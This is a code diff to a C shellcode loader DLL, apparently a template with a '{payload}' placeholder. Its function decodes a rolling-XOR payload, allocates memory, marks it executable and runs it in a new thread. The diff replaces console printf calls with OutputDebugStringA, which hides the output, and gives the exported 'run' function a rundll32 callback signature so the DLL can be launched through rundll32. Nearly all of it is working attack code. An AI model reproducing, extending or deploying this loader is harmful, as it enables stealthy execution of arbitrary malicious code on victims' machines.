@@ -42,13 +42,13 @@ int run_payload(BOOL wait_for_completion) {
         freopen("CONOUT$", "w", stdout);
         freopen("CONOUT$", "w", stderr);
     }    
-    printf("Running shellcode...\n");
+    OutputDebugStringA("Running shellcode...\n");
     {payload}
     decode_rolling_xor(payload, sizeof(payload), initial_key);
     SIZE_T bufsize = sizeof(payload);
     print_buffer_array(payload, sizeof(payload));
     // 1. Allocate a private memory block with Read/Write permissions
-    printf("Allocating memory for shellcode execution...\n");
+    OutputDebugStringA("Allocating memory for shellcode execution...\n");
     LPVOID exec_mem = VirtualAlloc(
         NULL, 
         bufsize, 
@@ -61,7 +61,7 @@ int run_payload(BOOL wait_for_completion) {
         return 1;
     }
 
-    printf("copying shellcode to allocated memory...\n");
+    OutputDebugStringA("copying shellcode to allocated memory...\n");
     // 2. Copy the shellcode bytes into the allocated memory
     RtlCopyMemory(exec_mem, payload, bufsize);
 
@@ -73,14 +73,14 @@ int run_payload(BOOL wait_for_completion) {
         PAGE_EXECUTE_READ, 
         &old_protect
     );
-    printf("Changing memory protection to PAGE_EXECUTE_READ...\n");
+    OutputDebugStringA("Changing memory protection to PAGE_EXECUTE_READ...\n");
 
     if (!protect_success) {
-        printf("Memory protection change failed.\n");
+        OutputDebugStringA("Memory protection change failed.\n");
         VirtualFree(exec_mem, 0, MEM_RELEASE);
         return 1;
     }
-    printf("Creating thread for shellcode execution...\n");
+    OutputDebugStringA("Creating thread for shellcode execution...\n");
     // 4. Create a thread pointing to the executable memory to run it
     HANDLE hThread = CreateThread(
         NULL, 
@@ -92,24 +92,24 @@ int run_payload(BOOL wait_for_completion) {
     );
 
     if (hThread == NULL) {
-        printf("Thread creation failed.\n");
+        OutputDebugStringA("Thread creation failed.\n");
         VirtualFree(exec_mem, 0, MEM_RELEASE);
         return 1;
     }
 
     // 5. Wait for the shellcode execution to complete
     if (wait_for_completion) {
-        printf("Waiting for shellcode execution to complete...\n");
+        OutputDebugStringA("Waiting for shellcode execution to complete...\n");
         WaitForSingleObject(hThread, INFINITE);
     }
 
     // Cleanup handles and memory
-    printf("Cleaning up handles and memory...\n");
+    OutputDebugStringA("Cleaning up handles and memory...\n");
     CloseHandle(hThread);
     // Not necessary to clean up the allocated memory
     // VirtualFree(exec_mem, 0, MEM_RELEASE);
 
-    printf("Shellcode executed successfully.\n");
+    OutputDebugStringA("Shellcode executed successfully.\n");
     fflush(stdout); 
     return 0;    
 }
@@ -134,10 +134,11 @@ LPVOID lpReserved ) // Reserved
     return TRUE;
 }
 
-__declspec(dllexport) void run()
+__declspec(dllexport) void CALLBACK run(HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdShow)
 {
     run_payload(TRUE);
 }
+
 
 __declspec(dllexport) void VoidFunc() {
     run_payload(TRUE);
